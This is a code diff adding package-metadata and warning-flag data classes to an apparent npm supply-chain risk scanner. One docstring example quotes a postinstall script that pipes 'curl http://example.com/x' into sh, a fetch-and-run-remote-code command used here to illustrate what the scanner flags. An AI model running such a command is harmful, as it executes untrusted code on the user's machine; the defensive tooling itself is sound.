@@ -1,7 +1,8 @@
 # models.py: the data shapes (user, scan, package, finding) used across the app.
 # Each shape is added in the step that first needs it.
-# Step 1 adds Package and DependencyResult.
+# Step 1 adds Package and DependencyResult. Phase 2 adds PackageMetadata and SignalFlag.
 from dataclasses import dataclass, field
+from datetime import datetime
 
 
 @dataclass(frozen=True)
@@ -131,3 +132,41 @@ class User:
     email: str
     password_hash: str
     created_at: str
+
+
+@dataclass
+class PackageMetadata:
+    """What the npm registry tells us about one package version (filled in by Phase 2, Step 2).
+
+    Every field except the name and version may be None, which means "we could not find out".
+    A signal must never raise a flag just because something is unknown.
+
+    Example: PackageMetadata(name="lodash", version="4.17.21", weekly_downloads=50_000_000, ...)
+    """
+
+    name: str
+    version: str
+    fetched_at: datetime | None = None    # when we asked the registry. Signals use it as "today", so test data never goes stale
+    first_published: datetime | None = None   # when the very first version of the package appeared
+    last_release: datetime | None = None      # when the newest version appeared
+    release_count: int | None = None          # how many versions exist
+    maintainers: list[str] | None = None      # npm accounts that may publish new versions
+    publisher: str | None = None              # who published THIS version
+    previous_publisher: str | None = None     # who published the version before it
+    weekly_downloads: int | None = None
+    install_scripts: dict[str, str] = field(default_factory=dict)  # e.g. {"postinstall": "node setup.js"}; empty = none
+    repository_url: str | None = None
+    has_provenance: bool | None = None        # True if npm can prove which build and repository made it
+
+
+@dataclass(frozen=True)
+class SignalFlag:
+    """One warning sign about one package, written by a signal (see app/signals/).
+
+    Example: SignalFlag(signal_id="install_script", points=0.9,
+             reason='Its postinstall script runs "curl http://example.com/x | sh".')
+    """
+
+    signal_id: str   # which signal raised it, e.g. "typosquat"
+    points: float    # 0 to 1: how worrying it is (1 = as bad as it gets)
+    reason: str      # plain English, shown to the user
